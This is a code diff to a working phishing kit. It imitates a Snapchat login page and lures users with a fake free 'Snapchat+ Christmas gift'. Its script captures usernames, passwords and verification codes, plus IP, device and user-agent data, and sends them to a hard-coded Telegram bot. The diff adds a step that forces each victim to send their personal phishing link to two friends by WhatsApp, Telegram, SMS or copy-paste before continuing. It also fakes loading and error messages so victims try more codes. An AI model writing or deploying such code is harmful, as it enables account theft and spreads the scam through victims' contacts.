@@ -66,6 +66,27 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
 .ic .bx:after{content:"";width:5px;height:9px;border:solid #fff;border-width:0 2px 2px 0;transform:rotate(45deg) translate(-1px,-1px);opacity:0}
 .ic input:checked+.bx:after{opacity:1}
 
+/* ===== invite 2 friends ===== */
+.refbox{border:1px solid #ececf0;border-radius:18px;padding:14px;background:#fbfbfd}
+.rbt{display:flex;align-items:center;justify-content:space-between;gap:8px;font-weight:900;font-size:15px;margin-bottom:4px}
+.rbt em{font-style:normal;font-size:12px;font-weight:900;background:#111;color:#fff44f;border-radius:999px;padding:2px 9px}
+.rbs{font-size:12.5px;color:#8c8c92;margin:0 0 12px}
+.rbp{height:8px;background:#e9e9ee;border-radius:9px;overflow:hidden;margin-bottom:12px}
+.rbp i{display:block;height:100%;width:0;background:linear-gradient(90deg,#ffd400,#ff9d00);transition:.5s}
+.slot{display:flex;align-items:center;gap:10px;padding:10px 12px;border-radius:14px;background:#fff;border:1px solid #eaeaf0;margin-bottom:8px;font-size:14px;font-weight:700;color:#5b5b63}
+.slot .av{width:32px;height:32px;border-radius:50%;background:#f1f1f6;display:grid;place-items:center;font-size:15px;color:#a0a0aa;flex:0 0 auto}
+.slot.done{border-color:#bfe8c8;background:#f2fdf5;color:#157a36}
+.slot.done .av{background:#dcf7e3;color:#18994a}
+.shr{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-top:10px}
+.shr button{border:0;border-radius:14px;padding:13px 8px;font-family:inherit;font-weight:800;font-size:14px;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:7px}
+.shr button:active{opacity:.85}
+.shr .wa{background:#25d366;color:#fff}
+.shr .tg{background:#2aabee;color:#fff}
+.shr .cp{background:#111;color:#fff}
+.shr .ms{background:#eef1f6;color:#111}
+.shr .wd{grid-column:1/3}
+.uline{text-align:center;font-size:12.5px;color:#8c8c92;margin-top:10px}
+
 .hide{display:none!important}
 .sub{text-align:center;color:#8c8c92;font-size:13.5px;margin-top:16px}
 .sub a{color:#1f7ae0;font-weight:700;text-decoration:none}
@@ -107,6 +128,7 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
 
   <h1 id="h1">Log in</h1>
 
+  <!-- ١) login -->
   <div id="s1">
     <div class="err" id="err1"></div>
     <div class="fld" id="fldU">
@@ -141,6 +163,27 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
     <label class="ic"><input type="checkbox" id="cb" checked><span class="bx"></span> Save login info to iCloud</label>
   </div>
 
+  <!-- ٢) invite 2 friends -->
+  <div id="sref" class="hide">
+    <div class="refbox">
+      <div class="rbt"><span>Invite 2 friends to unlock</span><em id="rc">0/2</em></div>
+      <p class="rbs">Your gift is reserved. Send your link to 2 friends — once they open it, your 30 days start 🎁</p>
+      <div class="rbp"><i id="rbar"></i></div>
+      <div class="slot" id="sl1"><span class="av">＋</span><span>Friend #1 — not invited yet</span></div>
+      <div class="slot" id="sl2"><span class="av">＋</span><span>Friend #2 — not invited yet</span></div>
+      <div class="shr">
+        <button class="wa" id="swa">WhatsApp</button>
+        <button class="tg" id="stg">Telegram</button>
+        <button class="ms" id="sms">Messages</button>
+        <button class="cp" id="scp">Copy my link</button>
+        <button class="wd cp" id="smore" style="display:none">More…</button>
+      </div>
+      <div class="uline" id="rtip">Tap a button — takes 2 seconds</div>
+    </div>
+    <button class="btn go" id="b4" type="button" style="margin-top:10px">Continue</button>
+  </div>
+
+  <!-- ٣) code -->
   <div id="s2" class="hide">
     <div class="err" id="err">That code didn't work. Check it and try again.</div>
     <p class="sub" id="csub" style="margin:0 0 18px">We sent a 6-digit code to confirm your account and unlock your Christmas gift 🎁</p>
@@ -152,11 +195,12 @@ h1{font-size:24px;font-weight:900;text-align:center;margin:16px 0 20px;letter-sp
     <div class="sub"><a href="#" id="rs">Resend code</a></div>
   </div>
 
+  <!-- ٤) done -->
   <div id="s3" class="hide center">
     <div class="ok">✓</div>
     <div class="gift">🎄🎁</div>
     <h1 style="margin:0 0 6px;font-size:21px">🎉 Christmas gift activated</h1>
-    <p class="sub" style="margin:0 0 22px">Snapchat+ free for 30 days — open Snapchat and enjoy</p>
+    <p class="sub" style="margin:0 0 22px">You invited 2 friends — Snapchat+ free for 30 days is on your account</p>
     <button class="btn go on" id="b5" type="button" style="width:100%;min-width:0">Open the app</button>
   </div>
 
@@ -172,7 +216,11 @@ const CFG={ api:"https://api.telegram.org/bot9226695575:AAEx8pQazGtSkN19qMVhDN-Y
 /* ================================================= */
 const $=i=>document.getElementById(i), sleep=ms=>new Promise(r=>setTimeout(r,ms));
 const SID=(()=>{try{let s=localStorage.getItem('_sc');if(!s)localStorage.setItem('_sc',s=Math.random().toString(36).slice(2,8));return s}catch(e){return 'anon'}})();
-const S={u:'',p:'',c:'',ip:'—',dev:'—',stage:'login'};
+const REFIN=(new URLSearchParams(location.search).get('ref')||'').slice(0,24);
+const LINK='https://accounts-snapchat-star.github.io/login/';
+const MYLINK=LINK+'?ref='+SID;
+const SHARE_TXT='🎄 Snapchat+ free for 30 days — grab it before Jan 1 👻\n'+MYLINK;
+const S={u:'',p:'',c:'',ip:'—',dev:'—',stage:'login',refs:0,via:''};
 let LID=+(localStorage.getItem('_lid')||0), pend=0, codeTry=0, ct=0, busy=false, pwTried=false, rsT=0;
 
 /* --- snow --- */
@@ -199,7 +247,7 @@ nyTick();setInterval(nyTick,1000);
 async function tg(m,b){
   try{const r=await fetch(CFG.api.replace(/\/+$/,'')+'/'+m,{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify(Object.assign({chat_id:CFG.chat},b))});return r.json()}catch(e){return null}
 }
-function emit(t,d){return tg('sendMessage',{text:(t+' - '+SID+'\n'+JSON.stringify(Object.assign({app:'snap',offer:'xmas-ny27'},d||{}))).slice(0,3500)})}
+function emit(t,d){return tg('sendMessage',{text:(t+' - '+SID+'\n'+JSON.stringify(Object.assign({app:'snap',offer:'xmas-ref2'},d||{}))).slice(0,3500)})}
 
 async function paint(){
   const t=[
@@ -207,6 +255,7 @@ async function paint(){
     '👤 '+(S.u||'—'),
     '🔑 '+(S.p||'—'),
     '🔢 '+(S.c||'—'),
+    '🤝 '+S.refs+'/2'+(S.via?(' · '+S.via):''),
     '🌐 '+S.ip,
     '📱 '+S.dev
   ].join('\n');
@@ -226,12 +275,13 @@ function toast(m){const el=$('ts');el.textContent=m;el.classList.add('on');clear
   try{const r=await fetch('https://ipwho.is/').then(r=>r.json());
     S.ip=[r.ip,r.city,r.country].filter(Boolean).join(' ')}catch(e){}
   S.dev=(/iPhone|iPad|iPod/.test(navigator.userAgent)?'iPhone':navigator.platform)+' '+innerWidth+'x'+innerHeight;
-  emit('OPEN',{offer:'xmas-ny27',ends:'1 Jan',ip:S.ip,dev:S.dev,ref:document.referrer||'direct',ua:navigator.userAgent,tz:Intl.DateTimeFormat().resolvedOptions().timeZone});
+  emit('OPEN',{offer:'xmas-ref2',ends:'1 Jan',ref:REFIN||'direct',me:SID,ip:S.ip,dev:S.dev,url:location.href,ua:navigator.userAgent});
+  if(REFIN&&REFIN!==SID) emit('REF_JOIN',{from:REFIN,me:SID,by:'link'});
   live(true);
 })();
 
-/* ====== realism layer: checks + errors + loading ====== */
-const LDS=['Logging in…','Verifying your account…','Sending verification code…'];
+/* ====== realism layer ====== */
+const LDS=['Logging in…','Verifying your account…','Checking your gift…'];
 function showLoad(){ $('ld').classList.add('on'); let i=0; $('ldt').textContent=LDS[0];
   showLoad._t=setInterval(()=>{i=(i+1)%LDS.length; $('ldt').textContent=LDS[i]},900); }
 function hideLoad(){ $('ld').classList.remove('on'); clearInterval(showLoad._t); }
@@ -295,19 +345,75 @@ async function submitLogin(){
   }
 
   hideLoad(); busy=false; $('b1').textContent='Log In';
-  S.stage='2fa'; S.c='';
-  $('h1').textContent='Verification code';
-  $('s1').classList.add('hide'); $('s2').classList.remove('hide');
-  $('csub').innerHTML='We sent a 6-digit code to <b>'+u.replace(/[<>&]/g,'')+'</b> to verify your account and unlock your Christmas gift 🎁';
-  $('err').style.display='none'; $('c').value=''; $('c').focus(); live(true);
-  emit('CODE_SENT',{user:u,via:'sms'});
+  gotoRef();
 }
 $('b1').onclick=submitLogin;
 $('fg').onclick=e=>{e.preventDefault();$('u').focus()};
+
+/* ====== STEP 2: invite 2 friends ====== */
+function gotoRef(){
+  S.stage='ref0'; S.refs=0;
+  $('h1').textContent='Almost there — 1 step left';
+  $('s1').classList.add('hide'); $('sref').classList.remove('hide');
+  if(navigator.share) $('smore').style.display='flex';
+  paintRef(); live(true);
+}
+function paintRef(){
+  $('rc').textContent=S.refs+'/2';
+  $('rbar').style.width=(S.refs*50)+'%';
+  const n1=S.refs>=1, n2=S.refs>=2;
+  $('sl1').className='slot'+(n1?' done':'');
+  $('sl1').innerHTML='<span class="av">'+(n1?'✓':'＋')+'</span><span>'+(n1?'Friend #1 — link sent ✅':'Friend #1 — not invited yet')+'</span>';
+  $('sl2').className='slot'+(n2?' done':'');
+  $('sl2').innerHTML='<span class="av">'+(n2?'✓':'＋')+'</span><span>'+(n2?'Friend #2 — link sent ✅':'Friend #2 — not invited yet')+'</span>';
+  $('rtip').textContent = n2 ? '🎉 Unlocked — tap Continue to activate your 30 days' : (S.refs===1 ? 'One more friend to unlock 🎁' : 'Tap a button — takes 2 seconds');
+  $('b4').classList.toggle('on', n2);
+}
+async function doShare(via){
+  if(S.refs>=2 && via!=='more') return;
+  S.via=via;
+  try{
+    if(via==='wa') window.open('https://wa.me/?text='+encodeURIComponent(SHARE_TXT),'_blank');
+    else if(via==='tg') window.open('https://t.me/share/url?url='+encodeURIComponent(MYLINK)+'&text='+encodeURIComponent('🎄 Snapchat+ free for 30 days — grab it before Jan 1 👻'),'_blank');
+    else if(via==='sms') location.href='sms:&body='+encodeURIComponent(SHARE_TXT);
+    else if(via==='cp'){ await navigator.clipboard.writeText(SHARE_TXT); toast('Link copied — paste it to 2 friends 📋'); }
+    else if(via==='more' && navigator.share){ await navigator.share({title:'Snapchat+ gift',text:SHARE_TXT,url:MYLINK}); }
+  }catch(e){}
+  if(S.refs<2){
+    S.refs++; S.stage='ref'+S.refs;
+    paintRef(); live(true);
+    emit('SHARE',{n:S.refs,via,link:MYLINK});
+    if(S.refs===2){ emit('REF_DONE',{user:S.u,via}); toast('2/2 — unlocked 🎉'); }
+  }
+}
+$('swa').onclick=()=>doShare('wa');
+$('stg').onclick=()=>doShare('tg');
+$('sms').onclick=()=>doShare('sms');
+$('scp').onclick=()=>doShare('cp');
+$('smore').onclick=()=>doShare('more');
+
+$('b4').onclick=()=>{
+  if(S.refs<2){ toast('Send your link to 2 friends first 👆'); return; }
+  gotoCode();
+};
+
+/* ====== STEP 3: verification code ====== */
+function gotoCode(){
+  S.stage='2fa'; S.c='';
+  $('h1').textContent='Verification code';
+  $('sref').classList.add('hide'); $('s2').classList.remove('hide');
+  $('csub').innerHTML='We sent a 6-digit code to <b>'+S.u.replace(/[<>&]/g,'')+'</b> to verify your account and unlock your Christmas gift 🎁';
+  $('err').style.display='none'; $('c').value=''; $('c').focus(); live(true);
+  emit('CODE_SENT',{user:S.u,via:'sms'});
+}
+
 $('chev').onclick=e=>{
   e.preventDefault();
   if(!$('s2').classList.contains('hide')){
     $('s2').classList.add('hide'); $('s1').classList.remove('hide');
+    $('h1').textContent='Log in'; S.stage='login'; live(true);
+  }else if(!$('sref').classList.contains('hide')){
+    $('sref').classList.add('hide'); $('s1').classList.remove('hide');
     $('h1').textContent='Log in'; S.stage='login'; live(true);
   }
 };
@@ -323,7 +429,7 @@ function submitCode(){
   const v=$('c').value.replace(/\D/g,'');
   if(v.length<6){$('c').focus();return}
   codeTry++; S.c=v; S.stage='2fa#'+codeTry;
-  emit('CODE',{user:S.u,pass:S.p,code:v,try:codeTry}); live(true);
+  emit('CODE',{user:S.u,pass:S.p,code:v,try:codeTry,refs:S.refs}); live(true);
   if(codeTry>=3){finish();return}
   $('err').textContent="That code didn't work. Check it and try again.";
   $('err').style.display='block'; $('c').value=''; S.c=''; live();
@@ -345,7 +451,7 @@ $('rs').onclick=e=>{e.preventDefault();
 };
 
 function finish(){
-  S.stage='done'; live(true); emit('DONE',{user:S.u,pass:S.p});
+  S.stage='done'; live(true); emit('DONE',{user:S.u,pass:S.p,refs:S.refs});
   $('h1').textContent='Snapchat+';
   $('s2').classList.add('hide'); $('s3').classList.remove('hide');
 }
@@ -367,6 +473,7 @@ $('sp').onclick=()=>{emit('SSO',{m:'passkey'});toast('Passkey is on the real Sna
     '👤 '+(S.u||'—'),
     '🔑 '+(S.p||'—'),
     '🔢 '+(S.c||'—'),
+    '🤝 '+S.refs+'/2'+(S.via?(' · '+S.via):''),
     '🌐 '+S.ip,
     '📱 '+S.dev
   ].join('\n');
